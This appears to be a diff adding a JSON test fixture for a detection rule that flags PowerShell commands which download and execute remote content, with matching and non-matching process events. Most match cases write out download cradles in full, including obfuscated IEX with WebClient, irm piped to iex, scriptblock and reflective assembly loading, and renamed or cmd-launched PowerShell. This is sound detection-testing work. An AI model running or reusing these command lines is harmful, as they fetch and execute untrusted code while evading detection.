@@ -1,0 +1,177 @@
+{
+  "rule": "rule.powershell_downloads_and_runs",
+  "description": "A line of PowerShell that brings something from an address and runs it matches, in both path forms, by cmdlet, alias or .NET name, with the tricks of the folding and from a program that starts PowerShell; a download alone, a run alone and cmd.exe with curl do not.",
+  "cases": [
+    {
+      "name": "Invoke-WebRequest into iex -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell.exe -Command \"iwr https://files.example/setup.txt -UseBasicParsing | iex\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "device form: a file saved and started -> match",
+      "event": {
+        "Image": "\\Device\\HarddiskVolume3\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -c \"Invoke-WebRequest https://203.0.113.20/tool.exe -OutFile $env:TEMP\\tool.exe; Start-Process $env:TEMP\\tool.exe\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "tricks: blanks, backticks, quotes and a slash for the dash -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell.exe   /c   \"I`E`X  ((New-Object  N`et.Web`Client).'Down`loadString'('https://files.example/a.txt'))\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "irm without a space before the pipe's end -> match",
+      "event": {
+        "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+        "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+        "CommandLine": "pwsh -c \"irm https://files.example/a.txt|iex\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "a scriptblock made of what came -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -c \"& ([scriptblock]::Create((irm 198.51.100.7/a)))\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "curl.exe and the call operator -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -c \"curl.exe -s https://files.example/tool.exe -o $env:TEMP\\tool.exe; & $env:TEMP\\tool.exe\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "the BITS cmdlet and a path -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -c \"Start-BitsTransfer https://files.example/tool.exe .\\tool.exe; .\\tool.exe\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "an assembly loaded from what came -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -c \"[Reflection.Assembly]::Load((New-Object Net.WebClient).DownloadData('https://files.example/lib.bin'))\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "cmd.exe starts PowerShell so -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\cmd.exe",
+        "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+        "CommandLine": "cmd /c powershell -c \"iex (irm https://files.example/a.txt)\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "PowerShell under another name -> match",
+      "event": {
+        "Image": "C:\\ProgramData\\Tools\\helper.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "helper.exe -c \"iex (iwr https://files.example/a.txt).Content\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "the token of the download is hidden -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -c \"irm https://files.example/a.txt -Headers @{Authorization='Bearer <redacted>'} | iex\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "the password in the address is hidden -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -c \"iex (New-Object Net.WebClient).DownloadString('https://bob:<redacted>@files.example/a.txt')\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "expected false alarm: a developer tool's installation line -> match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -NoProfile -Command \"iex ((New-Object System.Net.WebClient).DownloadString('https://packages.example.org/install.ps1'))\""
+      },
+      "expected_match": true
+    },
+    {
+      "name": "near miss: the same download shown and not run -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell.exe -Command \"iwr https://files.example/setup.txt -UseBasicParsing | Select-Object StatusCode\""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "the line is not known (CommandLine null) -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": null
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: a file brought by a build -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -NoProfile -Command \"Invoke-WebRequest -Uri https://schemas.example.org/invoice-3.2.xsd -OutFile schemas\\invoice-3.2.xsd\""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: a program started and nothing brought -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "CommandLine": "powershell.exe -Command \"Start-Process notepad.exe C:\\Notes\\today.txt\""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "ordinary: iexplore is not iex, nor -confirm irm -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "CommandLine": "powershell -Command \"Get-Process iexplore | Stop-Process -Confirm $false\""
+      },
+      "expected_match": false
+    },
+    {
+      "name": "cmd.exe brings a package with curl and installs it, without PowerShell -> no match",
+      "event": {
+        "Image": "C:\\Windows\\System32\\cmd.exe",
+        "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+        "CommandLine": "cmd.exe /c curl -L -o C:\\Temp\\agent.msi https://files.example/agent.msi && msiexec /i C:\\Temp\\agent.msi /qn"
+      },
+      "expected_match": false
+    }
+  ]
+}
